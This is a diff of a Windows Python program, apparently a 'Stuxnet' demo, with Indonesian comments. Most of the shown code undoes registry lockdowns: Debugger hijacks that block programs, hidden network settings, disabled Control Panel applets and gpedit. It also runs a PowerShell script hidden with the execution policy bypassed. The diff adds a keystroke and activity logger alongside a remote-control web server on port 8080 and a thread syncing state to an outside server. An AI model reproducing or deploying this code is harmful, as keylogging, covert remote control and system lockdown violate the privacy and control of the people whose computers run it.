+            if saved and "--blocked" not in saved.lower() and "stuxnet" not in saved.lower():
+                setv(hklm, keypath, "Debugger", saved, winreg.REG_SZ, w64)
+            else:
+                cur = getv(hklm, keypath, "Debugger", w64)
+                if cur is not None and ("--blocked" in str(cur).lower() or "stuxnet" in str(cur).lower()):
+                    delv(hklm, keypath, "Debugger", w64)
+
+        spv = ("hide:network-status;network-advancedsettings;network-airplanemode;"
+               "network-cellular;network-dialup;network-directaccess;network-ethernet;"
+               "network-wifisettings;network-mobilehotspot;network-proxy;network-vpn;"
+               "network-wifi;wifi-provisioning")
+        hklm_exp = r"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+        hkcu_exp = r"Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+        cpl = hkcu_exp + r"\DisallowCpl"
+
+        def restore_str(hive, sub, name, saved, lock_val, view=0):
+            if saved is not None and str(saved) != "":
+                setv(hive, sub, name, str(saved), winreg.REG_SZ, view)
+            else:
+                cur = getv(hive, sub, name, view)
+                if cur is not None and (lock_val is None or str(cur) == lock_val):
+                    delv(hive, sub, name, view)
+
+        if snap:
+            restore_str(hklm, hklm_exp, "SettingsPageVisibility", snap.get("hklm"), spv, w64)
+            restore_str(hkcu, hkcu_exp, "SettingsPageVisibility", snap.get("hkcu"), spv)
+            restore_str(hkcu, cpl, "1", snap.get("cpl1"), "ncpa.cpl")
+            restore_str(hkcu, cpl, "2", snap.get("cpl2"), "devmgmt.msc")
+            tray = snap.get("tray")
+            if tray is not None and str(tray) != "":
+                try:
+                    setv(hkcu, hkcu_exp, "HideSCANetwork", int(tray), winreg.REG_DWORD)
+                except Exception:
+                    pass
+            else:
+                if getv(hkcu, hkcu_exp, "HideSCANetwork") == 1:
+                    delv(hkcu, hkcu_exp, "HideSCANetwork")
+        else:
+            if getv(hklm, hklm_exp, "SettingsPageVisibility", w64) == spv:
+                delv(hklm, hklm_exp, "SettingsPageVisibility", w64)
+            if getv(hkcu, hkcu_exp, "SettingsPageVisibility") == spv:
+                delv(hkcu, hkcu_exp, "SettingsPageVisibility")
+            if getv(hkcu, cpl, "1") == "ncpa.cpl":
+                delv(hkcu, cpl, "1")
+            if getv(hkcu, cpl, "2") == "devmgmt.msc":
+                delv(hkcu, cpl, "2")
+            if getv(hkcu, hkcu_exp, "HideSCANetwork") == 1:
+                delv(hkcu, hkcu_exp, "HideSCANetwork")
+
+        # Group Policy Editor (gpedit.msc) dibuka kembali.
+        gp_mmc = r"Policies\Microsoft\MMC\{8FC0B734-A0E1-11D1-A7D3-0000F87571E3}"
+        restore_str(hklm, "SOFTWARE\\" + gp_mmc, "Restrict_Run",
+                    snap.get("gpMmcHklm"), "1", w64)
+        restore_str(hkcu, "Software\\" + gp_mmc, "Restrict_Run",
+                    snap.get("gpMmcHkcu"), "1")
+
+        # WiFi tidak boleh ikut mati: paksa radio On.
+        try:
+            radio_key = r"SYSTEM\CurrentControlSet\Control\RadioManagement\SystemRadioState"
+            with winreg.CreateKeyEx(hklm, radio_key, 0, winreg.KEY_SET_VALUE | w64) as k:
+                winreg.SetValueEx(k, "", 0, winreg.REG_DWORD, 0)
+        except Exception:
+            pass
+    except Exception:
+        pass
+
+
+def _run_netguard_cleanup_script(timeout=6.0):
+    """Jalankan mode -Cleanup netguard (service WLAN, adapter, radio WiFi,
+    reconnect profil) sebagai pelengkap pemulihan registry langsung."""
+    if os.name != "nt":
+        return
+    try:
+        base = os.environ.get("LOCALAPPDATA") or tempfile.gettempdir()
+        script = os.path.join(base, "STUXNET_DEMO", "netguard",
+                              "stuxnet_demo_netguard.ps1")
+        if not os.path.isfile(script):
+            return
+        subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive",
+             "-ExecutionPolicy", "Bypass", "-WindowStyle", "Hidden",
+             "-File", script, BASE_DIR, "-Cleanup"],
+            timeout=timeout,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
+        )
+    except Exception:
+        pass
+
 
 def main():
     # Pastikan speaker laptop tidak dalam kondisi mute sebelum demo dimulai.
@@ -3093,7 +3710,10 @@ def main():
 
     # Start Web Remote Controller Background Server (Port 8080)
     ok, port = start_remote_server(8080)
-    
+
+    # Rekam aplikasi aktif + ketikan selama sesi berjalan.
+    start_activity_logger()
+
     # Start sync thread ke server domain
     threading.Thread(target=_sync_state_to_server, daemon=True).start()
 
@@ -3101,8 +3721,12 @@ def main():
         # Jalan terus di background; server HTTP + sync tetap hidup tanpa console.
         while STATE.get("running", True):
             time.sleep(0.5)
-        # Beri waktu thread final-close mengirim closed:true ke server.
-        time.sleep(2.0)
+        # Tunggu thread final-close selesai kirim closed + buka kunci netguard.
+        try:
+            _FINAL_CLOSE_DONE.wait(12.0)
+        except Exception:
+            pass
+        time.sleep(0.3)
         return
 
     # Jump straight into the LIVE REALTIME COCKPIT!
